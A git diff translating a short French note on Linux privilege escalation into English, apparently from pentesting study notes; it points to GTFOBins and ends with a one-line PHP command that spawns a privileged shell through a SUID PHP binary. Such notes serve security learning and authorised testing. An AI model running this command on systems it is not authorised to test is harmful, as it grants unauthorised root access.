@@ -2,15 +2,15 @@
 icon: id-card
 ---
 
-# SUID (PHP) - Élévation de privilèges Linux
+# SUID (PHP) - Linux Privilege Escalation
 
-### Exemple avec PHP :
+Example with PHP:
 
-Nous recherchons sur le site [gtfonbins](https://gtfobins.github.io/) et filtrons par **php** :
+Search [GTFOBins](https://gtfobins.github.io/) and filter by **php**:
 
 <figure><img src="../../.gitbook/assets/Pasted image 20231120233643.png" alt=""><figcaption></figcaption></figure>
 
-Nous obtenons un **accès** au système:
+We get a **access** to the system:
 
 ```bash
 php -r "pcntl_exec('/bin/sh', ['-p']);"
